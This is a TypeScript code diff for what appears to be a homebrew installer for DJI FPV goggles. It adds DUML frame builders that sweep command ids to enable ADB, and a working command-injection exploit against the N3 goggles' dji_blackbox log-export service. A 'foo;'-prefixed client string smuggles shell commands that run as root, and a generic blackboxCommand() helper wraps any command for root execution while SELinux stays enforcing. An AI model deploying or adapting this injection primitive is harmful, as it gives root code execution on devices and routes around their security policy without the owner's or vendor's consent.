@@ -60,9 +60,36 @@ export function parseAll(buf: Uint8Array): Parsed[] {
 const PC = 0x2a;   // our address on the lane
 const u8 = (...b: number[]) => new Uint8Array(b);
 
+/** The command id recorded on the Goggles 3 (firmware 01.00.1600). */
+export const ADB_CMD_ID = 0x64;
+/** The sweep toolya uses: the id is not statically isolable and moves between builds and boots,
+ *  so the enabler tries a range and treats a USB disconnect as the success signal. */
+export const ADB_CMD_SWEEP: readonly [number, number] = [0x60, 0x6f];
+
+/** One ADB enable frame: cmdset 0x07, payload 01, to the goggles' system module 0x1b. */
+export function enableFrame(cmd: number, seq = 10001): Uint8Array {
+  return pack({ sender: PC, receiver: 0x1b, seq, flags: 0x40, cmdset: 0x07, cmd, payload: u8(0x01) });
+}
+
+export interface Candidate { cmd: number; frame: Uint8Array }
+
+/** Candidate enable ids in sweep order: ADB_CMD_ID first (the fast path on the G3), then the
+ *  whole range. A build that answers the recorded id costs one frame; any other build is found
+ *  by the sweep, which is what makes this model- and build-independent. */
+export function enableCandidates(
+  from: number = ADB_CMD_SWEEP[0],
+  to: number = ADB_CMD_SWEEP[1],
+  first: number = ADB_CMD_ID,
+): Candidate[] {
+  const ids: number[] = [];
+  if (first >= from && first <= to) ids.push(first);
+  for (let id = from; id <= to; id++) if (id !== first) ids.push(id);
+  return ids.map((cmd) => ({ cmd, frame: enableFrame(cmd) }));
+}
+
 /** The handshake the goggles expect before a service command: version query, link setup, and
- *  the module status reads; then the ADB enable itself (cmdset 0x07, cmd 0x64, payload 01, to
- *  the goggles' system module 0x1b; the command id for firmware 01.00.1600). */
+ *  the module status reads; then the ADB enable itself for `adbCmd` (default: the recorded
+ *  Goggles 3 id — use enableCandidates() when the build is not known). */
 export function enablePlan(adbCmd = 0x64): { handshake: Uint8Array[]; enable: Uint8Array } {
   let seq = 10000;
   const hs: Uint8Array[] = [
@@ -73,6 +100,49 @@ export function enablePlan(adbCmd = 0x64): { handshake: Uint8Array[]; enable: Ui
   ];
   for (let i = 0; i < 24; i++)
     hs.push(pack({ sender: PC, receiver: 0xbc, seq: seq++, flags: 0x40, cmdset: 0x00, cmd: 0x4f, payload: u8(1, 0, i, 0, 0, 0xe8, 3, 0, 0) }));
-  const enable = pack({ sender: PC, receiver: 0x1b, seq: 10001, flags: 0x40, cmdset: 0x07, cmd: adbCmd, payload: u8(0x01) });
+  const enable = enableFrame(adbCmd);
   return { handshake: hs, enable };
+}
+
+// The G3 route above does nothing on an N3. There, on firmware 01.00.0900, dji_blackbox
+// (module 0x5d, answers sender 0x0a only) runs its client string unquoted in a root shell
+// (busybox df | grep <string>; CVE-2026-133716). The DUML vector (sender 0x0a -> 0x5d, cmdset 0x19,
+// cmd 0x31, type 0x40, payload 01 02 00 <len> <string> 00, the "foo" probe marker and the reply
+// codes below) matches LAP87/OpenDJI tools/duml/exp_blackbox_rce.py (verified 2026-12-14). The
+// string starts with "foo;": what the export greps for, so it matches nothing by itself. What
+// follows runs as uid 0 in u:r:dji_services:s0 — the one domain the stock N3 policy lets write the
+// vendor_file type and start RAVEN's session. The enable string switches ADB on until the next
+// restart: the standard root-adb and USB-gadget reconfigure OpenDJI's staged boot-adb.sh performs,
+// inlined so nothing is written to the goggles. (That script's exact bytes were not byte-verified
+// here; the vector and reply codes were.) Reported by LAP87/OpenDJI findings for N3 fw 0900; not
+// yet verified on Recked hardware.
+//
+// SELinux is NOT toggled here. setenforce is denied to u:r:su:s0 and the N3 has no G3-style devmem
+// write of the kernel enforce word, so RAVEN installs with SELinux left Enforcing and uses this
+// same dji_services lane to perform the /vendor writes su:s0 is denied (the two-domain install;
+// see vendor.ts and goggles.ts). The G3 route makes SELinux permissive by other means
+// (goggles.ts makePermissive).
+const N3_ADB = "foo;setprop service.adb.root 1;setprop sys.usb.config none;sleep 1;setprop sys.usb.config rndis,mass_storage,bulk,acm,adb";
+
+function blackboxFrame(seq: number, s: string): Uint8Array {
+  const b = Array.from(s, (c) => c.charCodeAt(0));
+  if (b.length > 254) throw new Error("log export client string too long");
+  return pack({ sender: 0x0a, receiver: 0x5d, seq, flags: 0x40, cmdset: 0x19, cmd: 0x31,
+    payload: u8(0x01, 0x02, 0x00, b.length, ...b, 0x00) });
+}
+
+/** The N3 route: `probe` only asks whether the export answers (it did, and found nothing: e8;
+ *  later N3 firmware has it refuse this string), `enable` has it switch ADB on. Payload
+ *  01 02 00 <len> <client string> 00. */
+export function blackboxPlan(): { probe: Uint8Array; enable: Uint8Array } {
+  return { probe: blackboxFrame(0xe000, "foo"), enable: blackboxFrame(0xe001, N3_ADB) };
+}
+
+/** Run one shell command as uid 0 in u:r:dji_services:s0 over the log-export lane, without touching
+ *  ADB or the USB configuration. The command runs after the export's "foo" grep (which matches
+ *  nothing), so only `cmd` has effect; the lane returns a status byte, not the command's output, so
+ *  the caller verifies the result over ADB (u:r:su:s0). This is the write side of the two-domain
+ *  N3 install (vendor.ts). */
+export function blackboxCommand(cmd: string, seq = 0xe002): Uint8Array {
+  return blackboxFrame(seq, "foo;" + cmd);
 }
